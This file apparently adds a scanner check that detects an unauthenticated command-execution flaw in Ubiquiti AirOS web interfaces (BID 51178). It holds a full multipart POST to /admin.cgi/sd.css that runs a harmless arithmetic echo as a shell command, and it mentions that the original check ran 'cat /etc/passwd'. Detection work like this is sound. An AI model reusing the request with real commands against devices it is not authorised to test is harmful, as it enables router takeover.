@@ -1,0 +1,142 @@
+# Ubiquiti AirOS admin.cgi / adm.cgi unauthenticated command execution
+#
+# The AirOS web interface (airMAX / airGrid / NanoStation firmware before 5.x fixes) runs the "exec"
+# field of a multipart POST to /admin.cgi/sd.css (or /adm.cgi/sd.css) as a shell command without a valid
+# session: the request carries only a made-up AIROS_SESSIONID cookie. BID 51178.
+#
+# Detection (intrusive, QoD 97): the interface must first serve its "Device administration utility" page
+# at <path>/sd.css. The POST then runs `echo NOCTIS$((A+B))` with two random operands; finding NOCTIS
+# followed by their sum, which is never sent, proves command execution. Nothing is read from or written
+# to the device. A server that echoes the request body only returns the expression, never the sum.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_ubiquiti_airos_51178.nasl
+# (GPL-2.0-only). The NASL runs `cat /etc/passwd`; an arithmetic
+# marker proves the same thing without reading a file. No CVE applies, so no cvss.
+uid: 03f63d56-864f-4254-bbd7-6eb62529acdc
+name: "Ubiquiti AirOS admin.cgi unauthenticated command execution"
+description: |
+  Tests the web interface of Ubiquiti AirOS devices for the flaw that lets an unauthenticated request run
+  shell commands through admin.cgi / adm.cgi. The feed requests /admin.cgi/sd.css and /adm.cgi/sd.css,
+  requires the "Device administration utility" page, then posts a multipart form whose exec field makes
+  the shell print the sum of two random numbers. A reply that contains the sum, which is never sent,
+  confirms command execution. The command only prints a number; nothing on the device is read or changed.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [ubiquiti, airos, rce, command-injection, router, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/51178"
+  # OpenVAS/Greenbone NASL 2011/gb_ubiquiti_airos_51178.nasl (GPL-2.0-only)
+
+steps:
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(500000, 999999);
+      let b = rand_int(500000, 999999);
+      #{ a: "" + a, b: "" + b, marker: "NOCTIS" + (a + b) }
+
+  - id: init-page-1
+    action: set_var
+    var_name: page_1
+    var_value: {status: 0, body: ""}
+
+  - id: init-rce-1
+    action: set_var
+    var_name: rce_1
+    var_value: {status: 0, body: ""}
+
+  - id: page-1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: /admin.cgi/sd.css
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: page_1
+
+  - id: exec-1
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: /admin.cgi/sd.css
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'page_1.status == 200 && stridx(page_1.body, "<title>Device administration utility") >= 0'
+    headers:
+      Cookie: "AIROS_SESSIONID=a447a1b693b321f598389d6972ab5c18; ui_language=en_US"
+      Content-Type: "multipart/form-data; boundary=---------------------------15531490717347903902081461200"
+    body: "-----------------------------15531490717347903902081461200\r\nContent-Disposition: form-data; name=\"exec\"\r\n\r\necho NOCTIS$(({{p.a}}+{{p.b}}))\r\n-----------------------------15531490717347903902081461200\r\nContent-Disposition: form-data; name=\"action\"\r\n\r\ncli\r\n-----------------------------15531490717347903902081461200--\r\n"
+    store_as: rce_1
+
+  - id: report-1
+    action: match
+    source: rce_1.body
+    pattern: "NOCTIS[0-9]{7}"
+    condition: 'rce_1.status == 200 && stridx(rce_1.body, p.marker) >= 0'
+    on_match:
+      finding:
+        title: "Ubiquiti AirOS unauthenticated command execution via /admin.cgi/sd.css"
+        description: "A multipart POST to /admin.cgi/sd.css without a valid session made the device shell print the sum of two random numbers, so admin.cgi runs the exec field as a command."
+        remediation: "Upgrade the AirOS firmware to a release that fixes BID 51178 and restrict the management interface to trusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "POST /admin.cgi/sd.css with exec=echo NOCTIS$((a+b)) answered with the computed sum"
+      stop: true
+
+  - id: init-page-2
+    action: set_var
+    var_name: page_2
+    var_value: {status: 0, body: ""}
+
+  - id: init-rce-2
+    action: set_var
+    var_name: rce_2
+    var_value: {status: 0, body: ""}
+
+  - id: page-2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: /adm.cgi/sd.css
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: page_2
+
+  - id: exec-2
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: /adm.cgi/sd.css
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'page_2.status == 200 && stridx(page_2.body, "<title>Device administration utility") >= 0'
+    headers:
+      Cookie: "AIROS_SESSIONID=a447a1b693b321f598389d6972ab5c18; ui_language=en_US"
+      Content-Type: "multipart/form-data; boundary=---------------------------15531490717347903902081461200"
+    body: "-----------------------------15531490717347903902081461200\r\nContent-Disposition: form-data; name=\"exec\"\r\n\r\necho NOCTIS$(({{p.a}}+{{p.b}}))\r\n-----------------------------15531490717347903902081461200\r\nContent-Disposition: form-data; name=\"action\"\r\n\r\ncli\r\n-----------------------------15531490717347903902081461200--\r\n"
+    store_as: rce_2
+
+  - id: report-2
+    action: match
+    source: rce_2.body
+    pattern: "NOCTIS[0-9]{7}"
+    condition: 'rce_2.status == 200 && stridx(rce_2.body, p.marker) >= 0'
+    on_match:
+      finding:
+        title: "Ubiquiti AirOS unauthenticated command execution via /adm.cgi/sd.css"
+        description: "A multipart POST to /adm.cgi/sd.css without a valid session made the device shell print the sum of two random numbers, so admin.cgi runs the exec field as a command."
+        remediation: "Upgrade the AirOS firmware to a release that fixes BID 51178 and restrict the management interface to trusted networks."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "POST /adm.cgi/sd.css with exec=echo NOCTIS$((a+b)) answered with the computed sum"
+      stop: true
